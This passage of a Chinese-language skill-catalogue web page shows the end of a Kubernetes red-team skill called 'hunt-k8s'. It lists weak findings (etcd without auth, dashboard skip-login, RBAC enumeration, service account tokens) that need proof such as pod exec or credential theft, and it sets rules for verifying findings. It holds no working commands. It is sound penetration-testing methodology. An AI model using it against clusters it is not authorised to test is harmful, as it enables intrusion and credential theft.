exec, log exfil, or credential access.</li><li><strong>etcd without auth but encrypted</strong> — etcd may store encrypted secrets. Test secret decryption before claiming credential theft.</li><li><strong>Kubernetes dashboard without login</strong> — the dashboard&#x27;s skip-login option is a known misconfiguration. Test actual pod exec, not just visibility.</li><li><strong>RBAC enumeration without exploitation</strong> — listing roles is informational. Need to demonstrate what the roles allow you to do.</li><li><strong>Service account token without cluster-admin</strong> — default service account tokens have limited permissions. Verify the token&#x27;s actual permissions before claiming cluster takeover.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-k8s">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-k8s</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 60e6cdf64a1e6b0b2fdb17f37831379cf71b253ce794c1549176b648025c6d97</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
